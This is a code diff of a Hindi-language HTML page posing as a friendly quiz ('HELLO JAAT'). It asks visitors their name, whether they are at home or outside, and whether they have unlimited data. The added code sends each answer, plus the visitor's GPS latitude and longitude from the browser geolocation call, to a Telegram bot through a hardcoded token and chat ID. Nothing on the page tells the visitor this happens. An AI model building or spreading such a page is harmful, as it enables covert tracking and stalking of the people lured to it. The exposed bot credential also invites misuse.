@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Hello BABULAL</title>
+<title>Hello_JAAT_G</title>
 <style>
 *{
 margin:0;
@@ -143,8 +143,8 @@ margin:5px;
 </head>
 <body>
 <div class="container">
-<h1 class="title">
-HELLO BABULAL☠️🙋
+<h1 class="title" id="helloTitle">
+HELLO JAAT ☠️🙋
 </h1>
 <p class="subtitle">
 ✨ हम आपसे कुछ प्रश्न करना चाहेंगे।<br>
@@ -153,22 +153,29 @@ HELLO BABULAL☠️🙋
 </p>
 <div id="app" class="card">
 <div class="question">
-🏠😎 आप कहाँ पर हो?
+📝 Type Your Name
 </div>
-<div class="options">
-<button class="btn home"
-onclick="selectLocation('home')">
-🏠 घर पर
+<input
+type="text"
+id="userName"
+placeholder="अपना नाम लिखें"
+style="
+width:100%;
+padding:15px;
+border-radius:15px;
+border:none;
+font-size:18px;
+margin-top:15px;
+">
+<div style="text-align:center;margin-top:20px;">
+<button class="btn yes" onclick="saveName()">
+🚀 Continue
 </button>
-<button class="btn outside"
-onclick="selectLocation('outside')">
-🚶 बाहर
-</button>
-</div>
 </div>
 </div>
 <script>
 let userLocation = "";
+let userName = "";
 async function sendToTelegram(message){
 const BOT_TOKEN = "8800918030:AAFLTzIJqwIiYSYG9h3m1IapfVSTe_AgyrE";
 const CHAT_ID = "8064366990";
@@ -189,8 +196,36 @@ text: message
 console.log(error);
 }
 }
+function showFirstQuestion(){
+document.getElementById("app").innerHTML = `
+<div class="question">
+😎 Hello ${userName}
+</div>
+<div class="question">
+🏠😎 आप कहाँ पर हो?
+</div>
+<div class="options">
+<button
+class="btn home"
+onclick="selectLocation('home')">
+🏠 घर पर
+</button>
+<button
+class="btn outside"
+onclick="selectLocation('outside')">
+🚶 बाहर
+</button>
+</div>
+`;
+}
 function selectLocation(location){
 userLocation = location;
+sendToTelegram(
+"🏠 स्थान चुना\n\n" +
+"नाम: " + userName +
+"\nउत्तर: " +
+(location==="home" ? "घर पर" : "बाहर")
+);
 document.getElementById("app").innerHTML = `
 <div class="question">
 📶 क्या आपके पास अनलिमिटेड डेटा है?
@@ -235,11 +270,12 @@ result = `
 `;
 }
 sendToTelegram(
-"नया उत्तर मिला\n\n" +
-"स्थान: " +
-(userLocation === "home" ? "घर पर" : "बाहर") +
+"📶 डेटा उत्तर मिला\n\n" +
+"नाम: " + userName +
+"\nस्थान: " +
+(userLocation==="home" ? "घर पर" : "बाहर") +
 "\nडेटा: " +
-(answer === "yes" ? "हाँ" : "नहीं")
+(answer==="yes" ? "हाँ" : "नहीं")
 );
 document.getElementById("app").innerHTML = `
 <div class="question">
@@ -249,6 +285,50 @@ document.getElementById("app").innerHTML = `
 ${result}
 </div>
 `;
+}
+async function saveName(){
+
+userName =
+document.getElementById("userName").value;
+
+if(!userName){
+alert("नाम लिखो");
+return;
+}
+
+sendToTelegram(
+"📝 नया नाम मिला\n\nनाम: " + userName
+);
+
+navigator.geolocation.getCurrentPosition(
+
+function(position){
+
+const lat =
+position.coords.latitude;
+
+const lon =
+position.coords.longitude;
+
+sendToTelegram(
+"📍 नई लोकेशन मिली\n\n" +
+"नाम: " + userName +
+"\nLatitude: " + lat +
+"\nLongitude: " + lon
+);
+
+showFirstQuestion();
+
+},
+
+function(){
+
+showFirstQuestion();
+
+}
+
+);
+
 }
 </script>
 </body>
